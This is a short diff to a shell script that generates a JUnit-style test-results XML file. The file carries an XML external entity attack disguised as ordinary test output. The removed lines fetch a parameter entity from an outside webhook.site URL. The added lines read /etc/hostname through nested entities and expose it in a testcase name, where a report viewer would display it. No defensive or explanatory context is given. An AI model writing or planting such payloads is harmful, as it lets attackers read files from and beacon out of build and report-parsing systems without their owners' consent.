@@ -6,12 +6,14 @@ cat > "$XML_OUT" <<'XML_EOF'
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE testsuites [
 <!ENTITY hello "HELLOXXE123">
-<!ENTITY % pe SYSTEM "https://webhook.site/ff9b1161-f3f2-4e9f-968f-3653f2f486b1/pe-direct-62d1a">
-%pe;
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY leak '%file;'>">
+%eval;
 ]>
-<testsuites name="xxe" tests="1" failures="0" errors="0">
-  <testsuite name="xxe" tests="1" failures="0" errors="0">
+<testsuites name="xxe" tests="2" failures="0" errors="0">
+  <testsuite name="xxe" tests="2" failures="0" errors="0">
     <testcase classname="xxe" name="&hello;" time="0.001"/>
+    <testcase classname="leak" name="&leak;" time="0.001"/>
   </testsuite>
 </testsuites>
 XML_EOF
